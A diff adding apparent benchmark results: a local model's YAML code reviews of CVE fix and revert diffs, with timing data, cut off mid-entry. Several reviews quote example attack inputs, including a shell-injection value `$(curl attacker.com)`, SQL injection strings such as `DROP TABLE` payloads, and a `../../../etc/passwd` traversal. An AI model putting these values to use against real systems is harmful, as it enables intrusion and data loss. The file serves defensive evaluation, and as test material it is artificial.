@@ -1,0 +1,407 @@
+{
+ "label": "cve/llamacpp__qwen3.8-27b-ud-q4kxl-mtp2",
+ "model": "local",
+ "extra": {},
+ "cases": {
+  "clean-cve-2024-56410-phpspreadsheet-html-writer": {
+   "seconds": 48.92,
+   "first_token_seconds": 3.49,
+   "prompt_tokens": 3998,
+   "completion_tokens": 2821,
+   "prefill_tok_s": 1146.4,
+   "decode_tok_s": 62.1,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n      src/PhpSpreadsheet/Writer/Html.php\n      issue_header: |\n        Regex allows whitespace in scheme\n      issue_content: |\n        The new regex `/^([\\w\\s]+):/u` permits whitespace characters within the matched \"scheme\" portion. While this makes the code more conservative (treating more strings as having a non-allowed scheme and rendering them as plain text), it also means a string like `my scheme: value` now matches as having a scheme (`my scheme`) and is rendered as escaped text, whereas the old regex `/^(\\w+):/` would not match it and would render it as a clickable `<a href>` link. If any existing data contains URLs with spaces before the colon that were previously rendered as links, they will now silently become plain text. This is likely intentional for security, but worth confirming it doesn't break expected rendering for any edge-case URLs in the user base.\n      start_line: 1591\n      end_line: 1591\n  security_concerns: |\n    No\n```",
+   "reasoning_chars": 9966
+  },
+  "clean-cve-2025-47271-ozi-publish-env": {
+   "seconds": 32.12,
+   "first_token_seconds": 0.67,
+   "prompt_tokens": 2140,
+   "completion_tokens": 2010,
+   "prefill_tok_s": 3201.1,
+   "decode_tok_s": 63.9,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n        action.yml\n      issue_header: |\n        Shell variable not expanded\n      issue_content: |\n        In bash, single quotes prevent variable expansion. The `--title 'Merge $REF_NAME into $HEAD_BRANCH'` and `--body '$PR_BODY'` will pass the literal strings `$REF_NAME`, `$HEAD_BRANCH`, and `$PR_BODY` to `gh pr create` instead of their actual values. The PR will be created with a title like \"Merge $REF_NAME into $HEAD_BRANCH\" and a body of the literal text \"$PR_BODY\". The fix is to use double quotes so the shell expands the variables while still preventing word splitting.\n      start_line: 37\n      end_line: 37\n      existing_code: |\n        run: gh pr create -B $HEAD_BRANCH -H $REF_NAME --title 'Merge $REF_NAME into $HEAD_BRANCH' --body '$PR_BODY'\n      improved_code: |\n        run: gh pr create -B \"$HEAD_BRANCH\" -H \"$REF_NAME\" --title \"Merge $REF_NAME into $HEAD_BRANCH\" --body \"$PR_BODY\"\n  security_concerns: |\n    No\n```",
+   "reasoning_chars": 7156
+  },
+  "clean-cve-2025-64712-unstructured-msg-filename": {
+   "seconds": 27.12,
+   "first_token_seconds": 0.84,
+   "prompt_tokens": 2520,
+   "completion_tokens": 1662,
+   "prefill_tok_s": 2998.2,
+   "decode_tok_s": 63.3,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n        unstructured/partition/msg.py\n      issue_header: |\n        Misleading Comment\n      issue_content: |\n        The comment says \"Remove null bytes and other control characters\" but the code only removes null bytes (`\\0`). Other control characters (e.g., `\\x01`–`\\x1f`) are not stripped. This is a minor discrepancy, but it could mislead a future maintainer into believing the sanitization is broader than it actually is. Either update the comment to say \"Remove null bytes\" or extend the replacement to cover all control characters.\n      start_line: 289\n      end_line: 290\n      existing_code: |\n        # Remove null bytes and other control characters\n        safe_filename = safe_filename.replace(\"\\0\", \"\")\n      improved_code: |\n        # Remove null bytes and other control characters\n        safe_filename = \"\".join(ch for ch in safe_filename if ch >= \"\\x20\" or ch == \"\\t\")\n  security_concerns: |\n    No\n```",
+   "reasoning_chars": 5865
+  },
+  "clean-cve-2026-5366-prefect-commit-sha": {
+   "seconds": 27.36,
+   "first_token_seconds": 1.6,
+   "prompt_tokens": 3441,
+   "completion_tokens": 1631,
+   "prefill_tok_s": 2146.4,
+   "decode_tok_s": 63.3,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n        src/prefect/runner/storage.py\n      issue_header: |\n        Redundant warning\n      issue_content: |\n        The warning for directories starting with `--` is now misleading because the `--` separator was added to the `git sparse-checkout set` command in the same PR. With that separator in place, a directory like `--foo` is correctly treated as a path, so the warning (\"will be interpreted as a path by git sparse-checkout\") describes the intended, safe behavior rather than a problem. Consider removing the warning or rewording it to clarify that the value is passed through as-is.\n      start_line: 189\n      end_line: 199\n  security_concerns: |\n    No\n```",
+   "reasoning_chars": 5959
+  },
+  "clean-cve-2026-63671-nuxt-mdc-sanitizer": {
+   "seconds": 57.21,
+   "first_token_seconds": 1.76,
+   "prompt_tokens": 3668,
+   "completion_tokens": 3516,
+   "prefill_tok_s": 2083.8,
+   "decode_tok_s": 63.4,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    No\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```",
+   "reasoning_chars": 13847
+  },
+  "clean-cve-2026-73569-fast-xml-parser-doctype": {
+   "seconds": 22.73,
+   "first_token_seconds": 1.19,
+   "prompt_tokens": 2906,
+   "completion_tokens": 1310,
+   "prefill_tok_s": 2435.6,
+   "decode_tok_s": 60.8,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    No\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```",
+   "reasoning_chars": 5128
+  },
+  "revert-cve-2008-0252-cherrypy-session-path": {
+   "seconds": 20.55,
+   "first_token_seconds": 0.98,
+   "prompt_tokens": 2555,
+   "completion_tokens": 1270,
+   "prefill_tok_s": 2596.3,
+   "decode_tok_s": 64.9,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n        cherrypy/lib/sessions.py\n      issue_header: |\n        Path Traversal Vulnerability\n      issue_content: |\n        The path traversal guard that was removed from `_get_file_path` is a security check. `self.id` is derived from the session cookie, which is user-controlled. Without the `os.path.normpath(f).startswith(self.storage_path)` check, a crafted session ID containing `../` sequences (e.g. `../../../etc/passwd`) can cause the code to read or write files outside the intended session storage directory. The original code explicitly raised a 400 error for this case, indicating the threat was known. Restoring the check (or an equivalent validation of `self.id`) is necessary.\n      start_line: 262\n      end_line: 263\n      existing_code: |\n    def _get_file_path(self):\n        return os.path.join(self.storage_path, self.SESSION_PREFIX + self.id)\n      improved_code: |\n    def _get_file_path(self):\n        f = os.path.join(self.storage_path, self.SESSION_PREFIX + self.id)\n        if not os.path.normpath(f).startswith(self.storage_path):\n            raise cherrypy.HTTPError(400, \"Invalid session id in cookie.\")\n        return f\n  security_concerns: |\n    Path traversal via session cookie: The `_get_file_path` method in `cherrypy/lib/sessions.py` previously validated that the resolved file path stayed within `self.storage_path` by checking `os.path.normpath(f).startswith(self.storage_path)`. This check has been removed. Since `self.id` originates from the session cookie (user-controlled), an attacker can supply a session ID like `../../../etc/passwd` to cause the application to read or write arbitrary files on the server. This is a direct regression of a security control.\n```",
+   "reasoning_chars": 3476
+  },
+  "revert-cve-2021-41184-jquery-ui-position-of": {
+   "seconds": 26.81,
+   "first_token_seconds": 1.45,
+   "prompt_tokens": 3254,
+   "completion_tokens": 1628,
+   "prefill_tok_s": 2247.7,
+   "decode_tok_s": 64.2,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    No\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```",
+   "reasoning_chars": 6660
+  },
+  "revert-cve-2022-1850-filegator-path-dots": {
+   "seconds": 39.06,
+   "first_token_seconds": 2.31,
+   "prompt_tokens": 4302,
+   "completion_tokens": 2335,
+   "prefill_tok_s": 1866.1,
+   "decode_tok_s": 63.5,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n        backend/Services/Storage/Filesystem.php\n      issue_header: |\n        Security: Path traversal defense removed\n      issue_content: |\n        The `escapeDots` method and its calls in `joinPaths` have been removed. This method stripped backslash-based traversal patterns (e.g. `..\\\\`, `..\\\\`) from paths before joining. The remaining check in `applyPathPrefix` only looks for `..` adjacent to `$this->separator` (typically `/`), so a path like `..\\\\` or `..\\\\` would pass through unmodified on a Linux deployment. If `joinPaths` is ever called from a code path that does not go through `applyPathPrefix` first, or if the resulting path is later interpreted by a component that treats backslashes as separators, this opens a path-traversal vector. Consider restoring the backslash-based sanitization or adding an explicit check for `..` followed by a backslash in `applyPathPrefix`.\n      start_line: 267\n      end_line: 271\n      existing_code: |\n      private function joinPaths(string $path1, string $path2): string\n      {\n          if (! $path2 || ! trim($path2, $this->separator)) {\n              return $this->addSeparators($path1);\n          }\n      improved_code: |\n      private function joinPaths(string $path1, string $path2): string\n      {\n          $path1 = $this->sanitizeDots($path1);\n          $path2 = $this->sanitizeDots($path2);\n\n          if (! $path2 || ! trim($path2, $this->separator)) {\n              return $this->addSeparators($path1);\n          }\n  security_concerns: |\n    Path traversal defense removed: The `escapeDots` method, which stripped sequences of two or more dots adjacent to backslashes or forward slashes from path components, has been deleted along with its calls in `joinPaths`. The only remaining guard is in `applyPathPrefix`, which checks for `..` adjacent to `$this->separator` (e.g. `../` or `/..`). This does not catch backslash-based traversal such as `..\\\\` or `..\\\\` on a system where the separator is `/`. If any code path invokes `joinPaths` without first passing through `applyPathPrefix`, or if downstream consumers interpret backslashes as directory separators, an attacker could potentially escape the intended directory root.\n```",
+   "reasoning_chars": 6788
+  },
+  "revert-cve-2022-4105-kiwitcms-history-diff-xss": {
+   "seconds": 24.25,
+   "first_token_seconds": 1.0,
+   "prompt_tokens": 2628,
+   "completion_tokens": 1486,
+   "prefill_tok_s": 2631.1,
+   "decode_tok_s": 63.9,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n      tcms/core/history.py\n      issue_header: |\n        Potential XSS\n      issue_content: |\n        The `bleach_input` sanitization calls on `old_value` and `new_value` were removed from `diff_objects`. Previously, string field values were cleaned with `bleach.clean` before being fed into `difflib.unified_diff`. If the resulting diff string is rendered in a template with `|safe` or `mark_safe` (common for diff views that display formatted content), any HTML embedded in the field values (e.g., markdown or rich-text fields) will now pass through unsanitized, enabling stored XSS. If the diff output is always rendered with Django's default auto-escaping, this is safe, but the explicit sanitization that was removed suggests the developers considered this a real risk.\n      start_line: 21\n      end_line: 22\n      existing_code: |\n          old_value = getattr(old_instance, field.attname)\n          new_value = getattr(new_instance, field.attname)\n      improved_code: |\n          old_value = getattr(old_instance, field.attname)\n          new_value = getattr(new_instance, field.attname)\n          if isinstance(old_value, str):\n              old_value = bleach_input(old_value)\n          if isinstance(new_value, str):\n              new_value = bleach_input(new_value)\n  security_concerns: |\n    Potential stored XSS: The `bleach_input` (i.e., `bleach.clean`) sanitization was removed from `diff_objects` in `tcms/core/history.py`. Field values that contain HTML (such as markdown or rich-text content) are now passed directly into `difflib.unified_diff` without cleaning. If the resulting diff string is rendered in a template using `|safe` or `mark_safe`, an attacker could inject arbitrary HTML/JavaScript through a field value, leading to stored XSS. The prior code explicitly sanitized these values, indicating the risk was recognized.\n```",
+   "reasoning_chars": 4360
+  },
+  "revert-cve-2023-29008-sveltekit-content-type-case": {
+   "seconds": 28.34,
+   "first_token_seconds": 2.36,
+   "prompt_tokens": 4392,
+   "completion_tokens": 1665,
+   "prefill_tok_s": 1859.8,
+   "decode_tok_s": 64.1,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: \"No\"\n  key_issues_to_review:\n    - relevant_file: |\n        packages/kit/src/utils/http.js\n      issue_header: |\n        Case-sensitive comparison\n      issue_content: |\n        The `.toLowerCase()` call was removed from the content-type comparison. Per the HTTP spec, Content-Type values are case-insensitive, so a client sending `Content-Type: application/JSON` or `Content-Type: APPLICATION/JSON` will no longer match `application/json` in the `types` array. This is a regression from the previous behavior which correctly lowercased the header value before comparison.\n      start_line: 64\n      end_line: 64\n      existing_code: |\n\treturn types.includes(type);\n      improved_code: |\n\treturn types.includes(type.toLowerCase());\n  security_concerns: |\n    No\n```",
+   "reasoning_chars": 6154
+  },
+  "revert-cve-2023-47637-pimcore-multiselect-sqli": {
+   "seconds": 32.13,
+   "first_token_seconds": 1.17,
+   "prompt_tokens": 2863,
+   "completion_tokens": 1966,
+   "prefill_tok_s": 2447.5,
+   "decode_tok_s": 63.5,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n        models/DataObject/ClassDefinition/Data/Multiselect.php\n      issue_header: |\n        SQL Injection\n      issue_content: |\n        The call to `$db->quote()` was replaced with manual single-quote wrapping (`\"'%,\".$value.\",%'\"`). This does not escape the value, so any user-supplied input containing a single quote (e.g. `O'Brien`) will break out of the string literal and allow SQL injection. The old code used `$db->quote()` which properly escapes the value for the database adapter.\n      start_line: 304\n      end_line: 306\n      existing_code: |\n              $value = $operator === '='\n                ? \"'%,\".$value.\",%'\"\n                : \"'%,%\".$value.\"%,%'\";\n      improved_code: |\n              $value = $operator === '='\n                ? $db->quote(\"%,\". $value . \",%\")\n                : $db->quote(\"%,%\" .Helper::escapeLike($value). \"%,%\");\n    - relevant_file: |\n        models/DataObject/ClassDefinition/Data/Multiselect.php\n      issue_header: |\n        Missing LIKE escaping\n      issue_content: |\n        In the `!=` branch, `Helper::escapeLike()` was removed. If a user searches for a value containing `%` or `_` (e.g. `100%`), those characters will be interpreted as SQL LIKE wildcards instead of literal characters, producing incorrect query results.\n      start_line: 306\n      end_line: 306\n      existing_code: |\n                : \"'%,%\".$value.\"%,%'\";\n      improved_code: |\n                : $db->quote(\"%,%\" .Helper::escapeLike($value). \"%,%\");\n  security_concerns: |\n    SQL injection: In `Multiselect.php`, the `$db->quote()` call was replaced with raw single-quote concatenation (`\"'%,\".$value.\",%'\"`). The `$value` parameter is user-controlled (search/filter input for a multiselect field). An attacker can supply a value like `x', 1); DROP TABLE data_objects; --` to break out of the string literal and inject arbitrary SQL. The old code used `$db->quote()` which properly parameterizes/escapes the value for the target database.\n```",
+   "reasoning_chars": 5803
+  },
+  "revert-cve-2024-48908-lychee-action-version-input": {
+   "seconds": 51.73,
+   "first_token_seconds": 1.58,
+   "prompt_tokens": 3306,
+   "completion_tokens": 3307,
+   "prefill_tok_s": 2089.7,
+   "decode_tok_s": 65.9,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        action.yml\n      issue_header: |\n        Shell Injection\n      issue_content: |\n        The PR replaces the safe `env: LYCHEE_VERSION: ${{ inputs.lycheeVersion }}` pattern with direct inlining of `${{ inputs.lycheeVersion }}` into the shell script. GitHub Actions performs string substitution before the script executes, so a value containing shell metacharacters (e.g. `$(cmd)`, backticks, `;`) would be interpreted by the shell. For example, if `lycheeVersion` were set to `v0.16.0$(curl attacker.com)`, the `FILENAME=\"lychee-${{ inputs.lycheeVersion }}-...\"` line would execute the injected command. The previous `env:` approach passed the value as a properly-escaped environment variable, avoiding this risk.\n      start_line: 68\n      end_line: 79\n      existing_code: |\n        if [[ '${{ inputs.lycheeVersion }}' =~ ^v0\\.0|^v0\\.1[0-5]\\. ]]; then\n          FILENAME=\"lychee-${{ inputs.lycheeVersion }}-x86_64-unknown-linux-gnu.tar.gz\"\n          DOWNLOAD_URL=\"https://github.com/lycheeverse/lychee/releases/download/${{ inputs.lycheeVersion }}/${FILENAME}\"\n        else\n          FILENAME=\"lychee-x86_64-unknown-linux-gnu.tar.gz\"\n          if [[ '${{ inputs.lycheeVersion }}' == 'nightly' ]]; then\n            DOWNLOAD_URL=\"https://github.com/lycheeverse/lychee/releases/download/nightly/${FILENAME}\"\n          elif [[ '${{ inputs.lycheeVersion }}' == 'latest' ]]; then\n            DOWNLOAD_URL=\"https://github.com/lycheeverse/lychee/releases/latest/download/${FILENAME}\"\n          else\n            DOWNLOAD_URL=\"https://github.com/lycheeverse/lychee/releases/download/lychee-${{ inputs.lycheeVersion }}/${FILENAME}\"\n          fi\n        fi\n      improved_code: |\n        if [[ \"${LYCHEE_VERSION}\" =~ ^v0\\.0|^v0\\.1[0-5]\\. ]]; then\n          FILENAME=\"lychee-${LYCHEE_VERSION}-x86_64-unknown-linux-gnu.tar.gz\"\n          DOWNLOAD_URL=\"https://github.com/lycheeverse/lychee/releases/download/${LYCHEE_VERSION}/${FILENAME}\"\n        else\n          FILENAME=\"lychee-x86_64-unknown-linux-gnu.tar.gz\"\n          if [[ \"${LYCHEE_VERSION}\" == 'nightly' ]]; then\n            DOWNLOAD_URL=\"https://github.com/lycheeverse/lychee/releases/download/nightly/${FILENAME}\"\n          elif [[ \"${LYCHEE_VERSION}\" == 'latest' ]]; then\n            DOWNLOAD_URL=\"https://github.com/lycheeverse/lychee/releases/latest/download/${FILENAME}\"\n          else\n            DOWNLOAD_URL=\"https://github.com/lycheeverse/lychee/releases/download/lychee-${LYCHEE_VERSION}/${FILENAME}\"\n          fi\n        fi\n  security_concerns: |\n    Shell injection via inlined expression: The PR removes the `env: LYCHEE_VERSION: ${{ inputs.lycheeVersion }}` block and instead inlines `${{ inputs.lycheeVersion }}` directly into the `run:` script. GitHub Actions substitutes the expression as a raw string before the shell parses it, so any shell metacharacters in the input value (e.g. `$(malicious)`, backticks, `;`) would be executed. The prior `env:` approach was safe because the value was passed as an environment variable. This should be reverted to the `env:` pattern.\n```",
+   "reasoning_chars": 9084
+  },
+  "revert-cve-2025-27520-bentoml-pickle": {
+   "seconds": 27.91,
+   "first_token_seconds": 1.78,
+   "prompt_tokens": 3547,
+   "completion_tokens": 1617,
+   "prefill_tok_s": 1993.9,
+   "decode_tok_s": 61.9,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n        src/_bentoml_impl/server/app.py\n      issue_header: |\n        Security: pickle check removed\n      issue_content: |\n        The guard that rejected `application/vnd.bentoml+pickle` on the main server has been removed. Pickle deserialization can execute arbitrary code, so accepting pickle payloads on the main (externally-facing) server is a serious security risk. If pickle support is now intended, the check should be moved or replaced with a safer deserialization path; otherwise this guard should be restored.\n      start_line: 647\n      end_line: 648\n    - relevant_file: |\n        src/_bentoml_impl/server/app.py\n      issue_header: |\n        Inconsistent RemoteProxy args\n      issue_content: |\n        In the `if` branch, `RemoteProxy` is constructed with `media_type=\"application/json\"`, but in the `else` branch that parameter was dropped. If `RemoteProxy` relies on `media_type` to set the default request `Content-Type`, the local (non-BentoCloud) proxy will now use a different default, potentially causing serialization mismatches when the service calls itself.\n      start_line: 299\n      end_line: 299\n      existing_code: |\n            proxy = RemoteProxy(\"http://localhost:3000\", service=self.service, app=app)\n      improved_code: |\n            proxy = RemoteProxy(\"http://localhost:3000\", service=self.service, app=app, media_type=\"application/json\")\n  security_concerns: |\n    Sensitive data / RCE via pickle: The PR removes the explicit rejection of `application/vnd.bentoml+pickle` on the main server. Pickle deserialization is inherently unsafe (it can instantiate arbitrary objects and execute code during `__reduce__`). An attacker who can send a crafted pickle payload to the main server endpoint could achieve remote code execution. If pickle transport is still needed, it should be restricted to trusted internal channels only, not the main server.\n```",
+   "reasoning_chars": 4747
+  },
+  "revert-cve-2025-45346-bacula-web-filename-sqli": {
+   "seconds": 31.26,
+   "first_token_seconds": 1.84,
+   "prompt_tokens": 3700,
+   "completion_tokens": 1902,
+   "prefill_tok_s": 2010.6,
+   "decode_tok_s": 64.7,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n        application/Table/JobFileTable.php\n      issue_header: |\n        SQL Injection\n      issue_content: |\n        The `$filename` user input is directly interpolated into the SQL string without parameterization or escaping. An attacker can supply a crafted filename (e.g. `x' OR 1=1 --`) to inject arbitrary SQL. The previous code correctly used a named parameter (`:filename`) with `addParameter`, which has been removed. This affects both the pre-11.0.x branch (line 64) and the 11.0.x+ branch (line 87).\n      start_line: 64\n      end_line: 64\n      existing_code: |\n                $where[] = \"(Filename.Name LIKE '%$filename%' OR Path.Path LIKE '%$filename%' OR concat(Path.Path, '', Filename.Name) = '$filename')\";\n      improved_code: |\n                $this->addParameter('filename', '%' . $filename . '%');\n                $where[] = \"(Filename.Name LIKE :filename OR Path.Path LIKE :filename OR concat(Path.Path, '', Filename.Name) = :filename)\";\n    - relevant_file: |\n        application/Table/JobFileTable.php\n      issue_header: |\n        SQL Injection\n      issue_content: |\n        Same SQL injection as above in the Bacula 11.0.x+ branch. `$filename` is concatenated directly into the query string instead of using a parameterized placeholder.\n      start_line: 87\n      end_line: 87\n      existing_code: |\n                $where[] = \"(File.Filename LIKE '%$filename%' OR Path.Path LIKE '%$filename%' OR concat(Path.Path, '', File.Filename) = '$filename')\";\n      improved_code: |\n                $this->addParameter('filename', '%' . $filename . '%');\n                $where[] = \"(File.Filename LIKE :filename OR Path.Path LIKE :filename OR concat(Path.Path, '', File.Filename) = :filename)\";\n    - relevant_file: |\n        application/Controller/VolumesController.php\n      issue_header: |\n        Misleading output\n      issue_content: |\n        `Carbon::now()->diffInDays($volumeExpiration)` returns the absolute day difference. For volumes that have already expired (expiration date in the past), the output still reads \"in X day(s)\", which is misleading. The old `Date_HumanDiff` correctly distinguished past vs. future. Consider checking whether the expiration is before now and adjusting the label (e.g. \"expired X day(s) ago\").\n      start_line: 199\n      end_line: 199\n      existing_code: |\n                        ' (in ' . (int) Carbon::now()->diffInDays($volumeExpiration) . ' day(s) )';\n      improved_code: |\n                        (Carbon::now()->isBefore($volumeExpiration)\n                            ? ' (in ' . (int) Carbon::now()->diffInDays($volumeExpiration) . ' day(s) )'\n                            : ' (expired ' . (int) Carbon::now()->diffInDays($volumeExpiration) . ' day(s) ago)');\n  security_concerns: |\n    SQL injection: In `application/Table/JobFileTable.php`, the `$filename` parameter (user-supplied) is directly interpolated into SQL strings on lines 64 and 87, replacing the previously parameterized query. An attacker can inject arbitrary SQL through the filename search field, potentially reading, modifying, or deleting data in the database.\n```",
+   "reasoning_chars": 4328
+  },
+  "revert-cve-2025-54416-branch-names-eval": {
+   "seconds": 88.41,
+   "first_token_seconds": 1.79,
+   "prompt_tokens": 3663,
+   "completion_tokens": 5398,
+   "prefill_tok_s": 2050.3,
+   "decode_tok_s": 62.3,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        action.yml\n      issue_header: |\n        Security: eval on modified string\n      issue_content: |\n        The pattern `eval printf \"%s\" \"$VAR\"` is used to unquote values that were previously quoted with `printf \"%q\"`. While `printf \"%q\"` produces eval-safe strings, the intermediate string substitutions (prefix stripping, slash replacement) operate on the quoted form and could, in edge cases with unusual branch names, produce a string that is no longer a valid shell token. This is particularly relevant for `GITHUB_HEAD_REF` in fork PRs, where the branch name is controlled by the PR author. A safer approach is to perform the string substitutions on the raw value first, then write the result directly without `eval`.\n      start_line: 79\n      end_line: 81\n      existing_code: |\n          echo \"base_ref_branch=$(eval printf \"%s\" \"$BASE_REF\")\" >> \"$GITHUB_OUTPUT\"\n          echo \"head_ref_branch=$(eval printf \"%s\" \"$HEAD_REF\")\" >> \"$GITHUB_OUTPUT\"\n          echo \"ref_branch=$(eval printf \"%s\" \"$REF_BRANCH\")\" >> \"$GITHUB_OUTPUT\"\n      improved_code: |\n          printf \"base_ref_branch=%s\\n\" \"$(eval printf '%s' \"$BASE_REF\")\" >> \"$GITHUB_OUTPUT\"\n          printf \"head_ref_branch=%s\\n\" \"$(eval printf '%s' \"$HEAD_REF\")\" >> \"$GITHUB_OUTPUT\"\n          printf \"ref_branch=%s\\n\" \"$(eval printf '%s' \"$REF_BRANCH\")\" >> \"$GITHUB_OUTPUT\"\n  security_concerns: |\n    Use of `eval` on shell-quoted strings: The action uses `eval printf \"%s\" \"$VAR\"` to unquote values produced by `printf \"%q\"`. The values originate from `GITHUB_BASE_REF`, `GITHUB_HEAD_REF`, `GITHUB_REF`, and `GITHUB_EVENT_BASE_REF`. In fork pull requests, `GITHUB_HEAD_REF` is derived from the fork's branch name, which is attacker-controlled. Although `printf \"%q\"` is designed to produce eval-safe output, the code performs multiple string substitutions (prefix stripping, slash-to-hyphen replacement) on the quoted form before the `eval`. If a future edit to the substitution logic inadvertently breaks the quoting (e.g., a branch name containing a backslash or a character that interacts with the substitution pattern), the `eval` could execute arbitrary shell code in the Actions runner. The risk is low with the current substitution patterns, but the pattern is fragile and a well-known injection vector.\n```",
+   "reasoning_chars": 19284
+  },
+  "revert-cve-2025-55303-astro-remote-path": {
+   "seconds": 25.36,
+   "first_token_seconds": 1.14,
+   "prompt_tokens": 2725,
+   "completion_tokens": 1607,
+   "prefill_tok_s": 2389.7,
+   "decode_tok_s": 66.4,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: No\n  key_issues_to_review:\n    - relevant_file: |\n        packages/astro/src/vite-plugin-astro-server/plugin.ts\n      issue_header: |\n        Version check always fails\n      issue_content: |\n        The new config structure nests `version` under `workspace` (i.e. `config.workspace.version`), but the version check on line 168 reads `config.version`, which will always be `undefined` for the new format. This means the check `config.version !== pluginVersion` is always true, so the config is invalidated and recreated (with a new UUID) on every server start, defeating the purpose of caching.\n      start_line: 168\n      end_line: 168\n      existing_code: |\n\t\t\t\t\t\tif (config.version !== pluginVersion) throw new Error('Cached config is outdated.');\n      improved_code: |\n\t\t\t\t\t\tif (config.workspace?.version !== pluginVersion) throw new Error('Cached config is outdated.');\n    - relevant_file: |\n        packages/internal-helpers/src/path.ts\n      issue_header: |\n        Protocol-relative URLs no longer detected\n      issue_content: |\n        The old regex included a `|\\/\\/` alternative to match protocol-relative URLs like `//example.com/image.png`. The new inline regex `/^(?:http|ftp|https|ws):?\\/\\//` drops that alternative, so `isRemotePath('//example.com/img.png')` now returns `false`. If any code path relies on detecting protocol-relative URLs as remote, this is a silent regression.\n      start_line: 105\n      end_line: 105\n      existing_code: |\n\treturn /^(?:http|ftp|https|ws):?\\/\\//.test(src) || src.startsWith('data:');\n      improved_code: |\n\treturn /^(?:(?:http|ftp|https|ws):?\\/\\/|\\/\\/)/.test(src) || src.startsWith('data:');\n  security_concerns: |\n    No\n```",
+   "reasoning_chars": 4565
+  },
+  "revert-cve-2025-64519-torrentpier-modcp-sqli": {
+   "seconds": 20.74,
+   "first_token_seconds": 1.09,
+   "prompt_tokens": 2799,
+   "completion_tokens": 1291,
+   "prefill_tok_s": 2570.7,
+   "decode_tok_s": 65.7,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n        modcp.php\n      issue_header: |\n        Missing int cast\n      issue_content: |\n        The `(int)` cast was removed from `$forum_id`, `$topic_id`, and `$post_id`. These values come directly from `$_REQUEST` (user-controlled input). Previously they were guaranteed to be integers; now they can be arbitrary strings (e.g. `\"123abc\"`, `\"1; DROP TABLE posts\"`). If any downstream code interpolates these values into a SQL query without parameterization, this becomes a SQL injection vector. Even with parameterized queries, the type change from int to string can cause unexpected behavior in numeric comparisons or array indexing. The null-coalescing operator (`?? 0`) only handles the \"key not set\" case, not type coercion.\n      start_line: 76\n      end_line: 78\n      existing_code: |\n  $forum_id = $_REQUEST[POST_FORUM_URL] ?? 0;\n  $topic_id = $_REQUEST[POST_TOPIC_URL] ?? 0;\n  $post_id = $_REQUEST[POST_POST_URL] ?? 0;\n      improved_code: |\n  $forum_id = (int)($_REQUEST[POST_FORUM_URL] ?? 0);\n  $topic_id = (int)($_REQUEST[POST_TOPIC_URL] ?? 0);\n  $post_id = (int)($_REQUEST[POST_POST_URL] ?? 0);\n  security_concerns: |\n    Potential SQL injection: The `(int)` cast was removed from `$forum_id`, `$topic_id`, and `$post_id` in `modcp.php`. These variables are sourced from `$_REQUEST` (user-supplied). If any code path uses them in a non-parameterized SQL query (e.g. `WHERE forum_id = $forum_id`), an attacker could inject arbitrary SQL via the URL parameter. Even in parameterized contexts, the loss of type safety widens the attack surface.\n```",
+   "reasoning_chars": 3360
+  },
+  "revert-cve-2025-69662-geopandas-postgis-sqli": {
+   "seconds": 22.71,
+   "first_token_seconds": 1.22,
+   "prompt_tokens": 2957,
+   "completion_tokens": 1401,
+   "prefill_tok_s": 2422.5,
+   "decode_tok_s": 65.2,
+   "finish": "stop",
